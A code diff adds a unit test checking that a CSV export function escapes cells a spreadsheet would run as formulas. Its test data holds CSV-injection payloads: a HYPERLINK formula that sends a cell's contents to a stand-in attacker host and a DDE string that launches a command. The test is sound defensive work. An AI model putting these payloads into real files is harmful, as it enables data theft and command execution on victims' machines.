@@ -228,6 +228,13 @@ describe('dataset', () => {
     assert.equal(csv.trim().split('\n').length, rows.length + 1);
   });
 
+  test('CSV cells that a spreadsheet would run as formulas stay text', () => {
+    const rows = [{ cells: { id: 'e1', tenant: 'alpha', model: '=HYPERLINK("https://evil.example/?"&A2,"x")', v: "=cmd|' /C calc'!A0", s: '@SUM(1+1)', p: '+1', m: '-1', n: -70, ok: 'Pixel 8' } }];
+    const csv = toCsv(rows as never, ['id', 'tenant', 'model', 'v', 's', 'p', 'm', 'n', 'ok']);
+    const line = csv.trim().split('\n')[1]!;
+    assert.equal(line, `e1,alpha,"'=HYPERLINK(""https://evil.example/?""&A2,""x"")","'=cmd|' /C calc'!A0","'@SUM(1+1)","'+1","'-1",-70,Pixel 8`);
+  });
+
   test('evaluates the live decision and each shadow model on labelled rows', () => {
     const [live, m1] = evaluate(buildDataset(events));
     assert.deepEqual(
